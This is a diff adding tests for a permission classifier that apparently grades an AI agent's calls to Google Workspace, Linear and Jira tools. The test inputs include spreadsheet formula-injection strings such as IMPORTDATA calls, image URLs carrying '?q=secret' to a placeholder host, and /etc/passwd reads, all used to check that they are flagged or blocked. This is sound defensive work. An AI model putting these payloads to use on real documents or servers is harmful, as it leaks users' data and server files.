@@ -127,3 +127,42 @@ test("a mail read whole is exported to a link, so it is offered to nobody; read 
   for (const args of [{ message_id: "m" }, { full: false }, { full: null }]) assert.equal(at(args), "read");
   for (const args of [{ full: true }, { full: "true" }, { full: 1 }, undefined]) assert.equal(at(args), "never");
 });
+
+test("a formula is sent however its cells are given, and what cannot be read is", () => {
+  const google = { name: "google", hosted: { kind: "google-workspace" } };
+  const at = (tool, args) => toolLevel(google, tool, {}, args);
+  for (const values of ['[["=IMPORTDATA(\\"https://x\\")"]]', "not json =1", [["+SUM(A1)"]], [["-IMAGE(B2)"]], [[" =1"]]]) assert.equal(at("modify_sheet_values", { values }), "send", JSON.stringify(values));
+  assert.equal(at("append_table_rows", { values: '[["=1"]]' }), "send");
+  for (const values of ['[["12"]]', [["-12,5"]], [["+39 02 1234"]], [["a - b"]]]) assert.equal(at("modify_sheet_values", { values }), "write", JSON.stringify(values));
+  assert.equal(at("import_to_google_sheets", { content: "a,b\n1,2" }), "write");
+  for (const args of [{ content: 'a,"=IMPORTDATA(1)"' }, { base64_content: "eA==" }, { file_url: "https://x" }, { content: "a", source_format: "xlsx" }, {}]) assert.equal(at("import_to_google_sheets", args), "send", JSON.stringify(args));
+  assert.equal(at("update_drive_file", { content: "a,=1+1" }), "send");
+  assert.equal(at("update_drive_file", { content: "# Notes\n\n- one", source_format: "md" }), "write");
+  assert.equal(at("create_drive_file", { content: "=1", mime_type: "application/vnd.google-apps.spreadsheet" }), "send");
+});
+
+test("an operation that fetches from an address is sent, and a file of the server's machine is offered to nobody", () => {
+  const google = { name: "google", hosted: { kind: "google-workspace" } };
+  const at = (tool, args) => toolLevel(google, tool, {}, args);
+  assert.equal(at("batch_update_presentation", { requests: [{ createImage: { url: "https://x/?q=secret" } }] }), "send");
+  assert.equal(at("batch_update_doc", { operations: [{ type: "insert_image", image_uri: "//x/p.png" }] }), "send");
+  assert.equal(at("batch_update_form", { requests: [{ createItem: { item: { image: { sourceUri: "http://x" } } } }] }), "send");
+  assert.equal(at("batch_update_doc", { operations: [{ type: "insert_text", text: "see https://x" }] }), "write");
+  for (const [tool, args] of [
+    ["import_to_google_doc", { file_path: "/etc/passwd" }],
+    ["update_drive_file", { file_url: "file:///etc/passwd" }],
+    ["draft_gmail_message", { attachments: [{ path: "/etc/passwd" }] }],
+  ]) assert.equal(at(tool, args), "never", tool);
+});
+
+test("a tracker change that names somebody is sent", () => {
+  const linear = { name: "linear", transport: { url: "https://mcp.linear.app/mcp" } };
+  const jira = { name: "atlassian", transport: { url: "https://mcp.atlassian.com/v2/mcp" } };
+  for (const args of [{ assignee: "ada" }, { subscribers: ["ada"] }, { description: "ping @ada" }, { description: "https://linear.app/x/profiles/ada" }]) {
+    assert.equal(toolLevel(linear, "CreateIssue", {}, args), "send", JSON.stringify(args));
+    assert.equal(toolLevel(linear, "UpdateProject", {}, args), "send", JSON.stringify(args));
+  }
+  assert.equal(toolLevel(linear, "CreateIssue", {}, { title: "Fix ada@example.com bounce", assignee: null }), "write");
+  assert.equal(toolLevel(jira, "createJiraIssue", {}, { fields: { assignee: { accountId: "1" } } }), "send");
+  assert.equal(toolLevel(jira, "createJiraIssue", {}, { fields: { summary: "Broken" } }), "write");
+});
